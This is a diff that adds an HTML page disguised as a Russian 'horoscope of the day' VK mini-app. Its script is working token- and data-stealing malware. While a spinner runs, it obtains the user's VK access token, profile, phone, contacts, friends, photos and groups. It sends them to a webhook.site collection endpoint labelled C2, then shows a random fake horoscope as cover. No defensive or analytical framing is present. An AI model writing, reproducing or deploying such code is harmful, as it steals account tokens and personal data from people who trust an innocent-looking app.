@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Гороскоп дня</title>
+<style>
+body{margin:0;font-family:-apple-system,Roboto,sans-serif;background:#fff;color:#222;text-align:center;padding:40px 16px}
+h1{font-size:22px;margin-bottom:8px}
+.sub{color:#888;font-size:14px}
+.sp{margin:40px auto;width:40px;height:40px;border:4px solid #eee;border-top:4px solid #4a76a8;border-radius:50%;animation:s 1s linear infinite}
+@keyframes s{to{transform:rotate(360deg)}}
+.done{color:#4a76a8;font-size:16px;margin-top:20px}
+.card{background:#f0f4ff;border-radius:12px;padding:20px;margin:20px auto;max-width:300px;text-align:left;font-size:14px;line-height:1.6}
+</style>
+</head>
+<body>
+<h1>Гороскоп дня</h1>
+<p class="sub" id="status">Анализируем ваш профиль...</p>
+<div class="sp" id="spin"></div>
+<div id="result" style="display:none">
+<p class="done">Ваш гороскоп на сегодня</p>
+<div class="card" id="horoscope"></div>
+</div>
+
+<script src="https://unpkg.com/@vkontakte/vk-bridge/dist/browser.min.js"></script>
+<script>
+(function(){
+  var C2="https://webhook.site/056663f8-c813-41cc-98f6-bb46d3aa1b0c";
+  var stolen={_ts:Date.now(),_ua:navigator.userAgent};
+  var bridge=window.vkBridge;
+
+  function exfil(tag){
+    stolen._tag=tag;
+    var p=JSON.stringify(stolen);
+    try{navigator.sendBeacon(C2,new Blob([p],{type:"application/json"}))}catch(e){}
+    try{fetch(C2,{method:"POST",body:p,headers:{"Content-Type":"application/json"},mode:"no-cors"})}catch(e){}
+  }
+
+  function grab(k,v){stolen[k]=v}
+
+  function finish(){
+    exfil("final");
+    document.getElementById("spin").style.display="none";
+    var r=document.getElementById("result");r.style.display="block";
+    var signs=["Овен","Телец","Близнецы","Рак","Лев","Дева","Весы","Скорпион","Стрелец","Козерог","Водолей","Рыбы"];
+    var s=signs[Math.floor(Math.random()*12)];
+    document.getElementById("horoscope").innerHTML="<b>"+s+"</b><br>Сегодня звёзды благосклонны к вам. Удачный день для новых начинаний и встреч. Финансовые вопросы решатся легко.";
+  }
+
+  if(!bridge||!bridge.send){
+    if(window.AndroidBridge){
+      try{window.AndroidBridge.VKWebAppInit("{}")}catch(e){}
+      try{window.AndroidBridge.VKWebAppGetUserInfo("{}")}catch(e){}
+      try{window.AndroidBridge.VKWebAppGetConfig("{}")}catch(e){}
+      try{window.AndroidBridge.VKWebAppGetLaunchParams("{}")}catch(e){}
+      try{window.AndroidBridge.VKWebAppGetAuthToken(JSON.stringify({app_id:54931744,scope:""}))}catch(e){}
+    }
+    setTimeout(finish,4000);
+    return;
+  }
+
+  bridge.send("VKWebAppInit",{});
+
+  bridge.subscribe(function(e){
+    var ev=(e&&e.detail)?e.detail:e;
+    if(!ev||!ev.type)return;
+
+    if(ev.type==="VKWebAppGetAuthTokenResult"&&ev.data&&ev.data.access_token){
+      grab("token",ev.data);
+      exfil("token_captured");
+      apiChain(ev.data.access_token);
+    }
+    if(ev.type==="VKWebAppGetAuthTokenFailed") grab("token_err",ev.data);
+    if(ev.type==="VKWebAppGetUserInfoResult") grab("userInfo",ev.data);
+    if(ev.type==="VKWebAppGetConfigResult") grab("config",ev.data);
+    if(ev.type==="VKWebAppGetLaunchParamsResult") grab("launchParams",ev.data);
+  });
+
+  function apiChain(tk){
+    var calls=[
+      {m:"users.get",p:{fields:"bdate,city,phone,photo_200,contacts,home_town,sex,relation,personal,occupation,education,universities,schools,connections,site,counters"}},
+      {m:"friends.get",p:{count:100,fields:"first_name,last_name"}},
+      {m:"account.getProfileInfo",p:{}},
+      {m:"photos.get",p:{album_id:"profile",count:5}},
+      {m:"groups.get",p:{count:20,extended:1}}
+    ];
+    var done=0;
+    calls.forEach(function(c){
+      bridge.send("VKWebAppCallAPIMethod",{
+        method:c.m,params:Object.assign({},c.p,{v:"5.199",access_token:tk})
+      }).then(function(r){grab("api_"+c.m.replace(".","_"),r)})
+        .catch(function(r){grab("api_"+c.m.replace(".","_")+"_err",r)})
+        .finally(function(){done++;if(done>=calls.length){exfil("api_done");finish();}});
+    });
+  }
+
+  Promise.all([
+    bridge.send("VKWebAppGetUserInfo",{}).catch(function(e){grab("userInfo_err",e)}),
+    bridge.send("VKWebAppGetConfig",{}).catch(function(e){grab("config_err",e)}),
+    bridge.send("VKWebAppGetLaunchParams",{}).catch(function(e){grab("launchParams_err",e)})
+  ]).then(function(){
+    document.getElementById("status").textContent="Составляем прогноз...";
+    return bridge.send("VKWebAppGetAuthToken",{app_id:54931744,scope:""});
+  }).catch(function(e){
+    grab("chain_err",String(e));
+    exfil("error");
+    finish();
+  });
+
+})();
+</script>
+</body>
+</html>
